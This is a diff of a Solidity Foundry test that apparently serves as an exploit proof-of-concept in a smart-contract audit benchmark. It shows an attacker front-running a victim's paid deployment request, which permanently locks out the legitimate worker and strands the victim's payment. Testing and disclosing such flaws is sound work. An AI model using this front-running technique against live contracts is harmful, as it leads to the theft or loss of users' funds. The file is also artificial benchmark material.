@@ -2,86 +2,76 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "forge-std/Test.sol";
 
 contract Exploit_108_L14_r1 is ExhibitHarness {
-    address internal constant VICTIM = address(0xCAFE);
-    address internal constant ATTACKER = address(0xB0B);
-    address internal constant USER1 = address(0x1234);
-
-    uint256 internal constant COST = 100e18;
-    uint256 internal constant TOPUP = 1e18;
-
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        _configurePayment();
+        address victim = address(0xBEEF);
+        address attacker = address(0xBAD);
+        address legitWorker = workerAddress;
 
-        mockToken.mint(VICTIM, 1000e18);
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
+        _setupPayment();
+        _fundVictim(victim);
 
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        bytes32 pid1 = keccak256("project1");
+        bytes32 req1 = _createAgentFor(victim, pid1);
 
-        bytes32 p1 = keccak256("project-1");
-        bytes32 p2 = keccak256("project-2");
-
-        _createAndClaimFirst(p1);
-
-        uint256 initialBal = mockToken.balanceOf(VICTIM);
-
-        vm.prank(VICTIM);
-        bytes32 req2 = blueprint.createAgentWithToken(
-            p2, "proposal-2", address(0), "server-2", address(mockToken)
-        );
-        assertEq(mockToken.balanceOf(VICTIM), initialBal - COST, "victim paid create cost");
-
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(p2, req2);
-
-        vm.prank(workerAddress);
-        bool okAfter = _probe(
-            "workerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p2, req2)
-        );
-        assertFalse(okAfter, "legitimate worker blocked after attacker claim");
-
-        vm.prank(VICTIM);
-        blueprint.userTopUp(address(mockToken), TOPUP);
-
-        assertEq(
-            blueprint.userTopUpMp(VICTIM, address(mockToken)),
-            TOPUP,
-            "create cost was not credited as refund"
-        );
-        assertEq(
-            mockToken.balanceOf(VICTIM),
-            initialBal - COST - TOPUP,
-            "create cost irreversibly consumed"
-        );
-
-        (, address deployWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(deployWorker, ATTACKER, "attacker owns stuck request");
-    }
-
-    function _configurePayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
-    }
-
-    function _createAndClaimFirst(bytes32 p1) private {
-        vm.prank(USER1);
-        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(p1, "proposal-1", "server-1");
-
-        vm.prank(workerAddress);
+        vm.prank(legitWorker);
         bool okBefore = _probe(
-            "workerClaim",
+            "claim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p1, req1)
+            abi.encodeCall(blueprint.submitDeploymentRequest, (pid1, req1))
         );
-        assertTrue(okBefore, "legitimate worker claim before attack");
+        assertTrue(okBefore, "legit claim before should succeed");
+
+        bytes32 pid2 = keccak256("project2");
+        bytes32 req2 = _createAgentFor(victim, pid2);
+
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pid2, req2);
+
+        // Victim attempts to refresh/reclaim via config update; worker binding remains
+        vm.prank(victim);
+        blueprint.updateWorkerDeploymentConfig(address(mockToken), pid2, req2, "updatedConfig");
+
+        // Even after a long period, no timeout reassignment exists
+        vm.warp(block.timestamp + 30 days);
+
+        vm.prank(legitWorker);
+        bool okAfter = _probe(
+            "claim",
+            address(blueprint),
+            abi.encodeCall(blueprint.submitDeploymentRequest, (pid2, req2))
+        );
+        assertFalse(okAfter, "legit claim after should be blocked");
+
+        (, address boundWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(boundWorker, attacker, "request permanently bound to attacker");
+    }
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 10e18);
+    }
+
+    function _fundVictim(address victim) private {
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _createAgentFor(address user, bytes32 pid) private returns (bytes32 req) {
+        vm.prank(user);
+        req = blueprint.createAgentWithToken(
+            pid,
+            "base64Proposal",
+            address(0),
+            "https://server",
+            address(mockToken)
+        );
     }
 }
